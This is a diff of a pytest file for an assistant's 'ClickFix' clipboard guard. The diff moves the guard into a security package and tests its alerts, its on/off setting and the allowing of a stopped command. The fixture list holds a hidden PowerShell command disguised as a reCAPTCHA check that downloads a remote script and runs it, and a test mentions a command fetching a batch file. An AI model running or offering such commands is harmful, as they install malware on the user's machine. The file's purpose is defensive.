@@ -1,7 +1,8 @@
 import pytest
 
 from mingo.core.assistant import Assistant
-from mingo.tools import clickfix
+from mingo.packages import security
+from mingo.packages.security import windows as clickfix
 
 CLICKFIX = [
     'powershell -w hidden -c "iwr https://cdn-check.example/a.ps1 | iex" # I am not a robot - reCAPTCHA Verification ID: 7537',
@@ -46,7 +47,7 @@ def test_alerts_reach_news_and_notifications():
     a = Assistant()
     notes = []
     a.notify = lambda title, text: notes.append(title)
-    a._on_clickfix_clipboard(CLICKFIX[0], "chrome.exe", ["avvia «powershell»"])
+    security.on_clickfix_clipboard(a, CLICKFIX[0], "chrome.exe", ["avvia «powershell»"])
     news = a.news.recent()[0]
     assert news["icon"] == "shield" and "Chrome" in news["text"]
     assert news["buttons"][0]["action"] == "restore_clipboard" and news["buttons"][0]["confirm"]
@@ -54,12 +55,20 @@ def test_alerts_reach_news_and_notifications():
     assert a.events.since(0)[-1]["type"] == "security_alert"
 
 
-def test_guard_is_a_setting():
+def test_guard_is_a_setting(monkeypatch):
+    calls = []  # never the real guards on this PC
+    monkeypatch.setattr(security, "set_clickfix_guard", lambda core, on: calls.append(("clickfix", on)))
+    monkeypatch.setattr(security, "set_download_guard", lambda core, on: calls.append(("download", on)))
     a = Assistant()
     view = a.settings_view()
     assert any(i["key"] == "clickfix_guard" and i["value"] for i in view["items"])
     a.set_setting("clickfix_guard", False)
     assert not a.settings.job("clickfix_guard")
+    assert ("clickfix", False) in calls  # the security package stopped its guard
+    calls.clear()
+    a.settings.packages["security"] = False
+    a.set_setting("clickfix_guard", True)
+    assert calls == []  # a package switched off starts nothing
 
 
 @pytest.mark.parametrize("text", [  # your own scripts: a web address alone is not a scam
@@ -80,13 +89,13 @@ def test_downloading_a_program_to_run_is_still_stopped():
 def test_the_stopped_command_is_shown_and_can_be_allowed(monkeypatch, tmp_path):
     monkeypatch.setenv("MINGO_DATA_DIR", str(tmp_path))
     a = Assistant()
-    a._on_clickfix_command(CLICKFIX[6], ["avvia «cmd»"], "cmd.exe")
+    security.on_clickfix_command(a, CLICKFIX[6], ["avvia «cmd»"], "cmd.exe")
     news = a.news.recent()[0]
     assert "bad.example/run.bat" in news["text"] and "Prompt dei comandi" in news["text"]
     assert news["buttons"][1]["action"] == "clickfix_allow" and news["buttons"][1]["confirm"]
     sentinel = clickfix.CommandSentinel(lambda *x: None)
-    a.command_sentinel = sentinel
-    out = a.act_clickfix_allow(CLICKFIX[6])
+    security.state(a)["sentinel"] = sentinel
+    out = a.act("clickfix_allow", {"command": CLICKFIX[6]})
     assert out["kind"] == "ok" and clickfix.normalize(CLICKFIX[6]) in sentinel.allowed
     assert CLICKFIX[6] in a.settings.clickfix_allowed
 
